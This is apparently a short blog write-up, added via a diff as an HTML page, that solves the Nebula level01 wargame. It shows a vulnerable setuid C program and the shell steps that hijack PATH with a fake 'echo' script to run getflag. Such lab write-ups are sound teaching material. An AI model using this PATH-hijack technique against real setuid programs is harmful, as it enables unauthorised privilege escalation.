@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="en-us"><head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script>
+  <meta charset="utf-8" />
+  <meta http-equiv="X-UA-Compatible" content="IE=edge" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+   <meta name="description" content="There is a vulnerability in the below program that allows arbitrary
+programs to be executed, can you find it?
+To do this level, log in as the level01 account with the password
+level01. Files for this level can be found in /home/flag01.
+#include &lt;stdlib.h&gt;
+#include &lt;unistd.h&gt;
+#include &lt;string.h&gt;
+#include &lt;sys/types.h&gt;
+#include &lt;stdio.h&gt;
+
+int main(int argc, char **argv, char **envp)
+{
+     gid_t gid;
+     uid_t uid;
+     gid = getegid();
+     uid = geteuid();
+
+     // sets real GID, effective GID and saved set-GID of the calling process
+     setresgid(gid, gid, gid);
+     // sets real UID, effective UID and saved set-UID of the calling process
+     setresuid(uid, uid, uid);
+
+     system(&#34;/usr/bin/env echo and now what?&#34;);
+}
+flag01$ mkdir -p /tmp/fakebin
+flag01$ cat &gt; /tmp/fakebin/echo &lt;&lt;&#39;EOF&#39;
+#!/bin/bash
+/bin/getflag
+EOF
+flag01$ chmod &#43;x /tmp/fakebin/echo
+flag01$ PATH=/tmp/fakebin/
+flag01$ /usr/bin/env ./flag01
+You have successfully executed getflag on a target account
+The reason we need to explicitly run “env” as the first argument is to
+bypass Bash&rsquo;es internal echo command.">  
+
+  <title>
+    
+      nebula level01
+    
+  </title>
+
+
+  <link rel="shortcut icon" type="image/x-icon" href="/" />
+  
+  
+  
+  <link rel="stylesheet" href="/css/main.18e297f9c7b534b566a0a070712181cc69b4f1155e1b8d1fe541304605c4f6ab7d7460a557a004bf67fd09787aef348cf619f6dd8d310362898a41b1465ddd4d.css" integrity="sha512-GOKX&#43;ce1NLVmoKBwcSGBzGm08RVeG40f5UEwRgXE9qt9dGClV6AEv2f9CXh67zSM9hn23Y0xA2KJikGxRl3dTQ==" />
+  
+</head>
+<body a="auto">
+        <main class="page-content" aria-label="Content">
+            <div class="w">
+                <div class="post-meta">
+                    <a href="/">..</a>
+
+                    <p>
+                        <time datetime="2026-02-04 22:32:00 &#43;0200 EET">
+                            2026-02-04
+                        </time>
+                    </p>
+                </div>
+
+<article>
+    <h1>nebula level01</h1>
+
+    
+
+    <p>There is a vulnerability in the below program that allows arbitrary
+programs to be executed, can you find it?</p>
+<p>To do this level, log in as the level01 account with the password
+level01. Files for this level can be found in /home/flag01.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;stdlib.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;unistd.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;string.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;sys/types.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;stdio.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">int</span> <span style="color:#a6e22e">main</span>(<span style="color:#66d9ef">int</span> argc, <span style="color:#66d9ef">char</span> <span style="color:#f92672">**</span>argv, <span style="color:#66d9ef">char</span> <span style="color:#f92672">**</span>envp)
+</span></span><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>     <span style="color:#66d9ef">gid_t</span> gid;
+</span></span><span style="display:flex;"><span>     <span style="color:#66d9ef">uid_t</span> uid;
+</span></span><span style="display:flex;"><span>     gid <span style="color:#f92672">=</span> <span style="color:#a6e22e">getegid</span>();
+</span></span><span style="display:flex;"><span>     uid <span style="color:#f92672">=</span> <span style="color:#a6e22e">geteuid</span>();
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>     <span style="color:#75715e">// sets real GID, effective GID and saved set-GID of the calling process
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>     <span style="color:#a6e22e">setresgid</span>(gid, gid, gid);
+</span></span><span style="display:flex;"><span>     <span style="color:#75715e">// sets real UID, effective UID and saved set-UID of the calling process
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>     <span style="color:#a6e22e">setresuid</span>(uid, uid, uid);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>     <span style="color:#a6e22e">system</span>(<span style="color:#e6db74">&#34;/usr/bin/env echo and now what?&#34;</span>);
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><pre tabindex="0"><code class="language-nil" data-lang="nil">flag01$ mkdir -p /tmp/fakebin
+flag01$ cat &gt; /tmp/fakebin/echo &lt;&lt;&#39;EOF&#39;
+#!/bin/bash
+/bin/getflag
+EOF
+flag01$ chmod +x /tmp/fakebin/echo
+flag01$ PATH=/tmp/fakebin/
+flag01$ /usr/bin/env ./flag01
+You have successfully executed getflag on a target account
+</code></pre><p>The reason we need to explicitly run “env” as the first argument is to
+bypass Bash&rsquo;es internal echo command.</p>
+
+</article>
+
+            </div>
+        </main>
+    </body></html>
